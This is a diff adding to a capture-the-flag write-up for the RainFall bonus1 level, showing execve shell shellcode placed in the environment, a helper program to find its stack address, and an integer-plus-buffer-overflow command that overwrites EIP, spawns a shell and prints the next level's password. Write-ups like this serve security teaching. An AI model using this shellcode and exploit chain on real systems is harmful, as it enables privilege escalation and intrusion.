@@ -65,3 +65,54 @@ undefined4 main(undefined4 placeholder_0, char **envp, int32_t arg_ch)
     return uVar1;
 }
 ```
+
+Similar to the last exercise, we also going to put our shellcode in the environment and overwrite the EIP to that location
+```shell
+bonus1@RainFall:~$ export A=$(python -c "print '\x31\xc0\x99\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\xb0\x0b\xcd\x80'")
+bonus1@RainFall:~$ env
+A=1��Ph//shh/bin��PS��
+[...]
+```
+
+We find out where our shellcode is on the stack
+
+```c
+#include <stdio.h>
+
+int main(int argc, char *argv[])
+{
+  int j;
+  printf("Argument vector:\n");
+  for (j = 0; ; j++) {
+    if (argv[j] == NULL) break;
+    printf("%2d: %p %s\n", j, argv[j], argv[j]);
+  }
+  printf("Environment vector:\n");
+  for (j++; ; j++) {
+    if (argv[j] == NULL) break;
+    printf("%2d: %p %s\n", j, argv[j], argv[j]);
+  }
+  return 0;
+}
+```
+
+We can compile and run it in /tmp.
+
+```shell
+bonus1@RainFall:/tmp$ gcc env_addr.c
+bonus1@RainFall:/tmp$ ./a.out
+[...]
+Environment vector:
+ 2: 0xbffffe22 A=1��Ph//shh/bin��PS��
+[...]
+```
+
+With this we can build our payload and run it
+
+```shell
+bonus1@RainFall:~$ ./bonus1 -2147483633 $(python -c "print 'A'*56 + '\x24\xfe\xff\xbf'")                                                           
+$ whoami
+bonus2
+$ cat /home/user/bonus2/.pass
+579bd19263eb8655e4cf7b742d75edf8c38226925d78db8163506f5191825245
+```
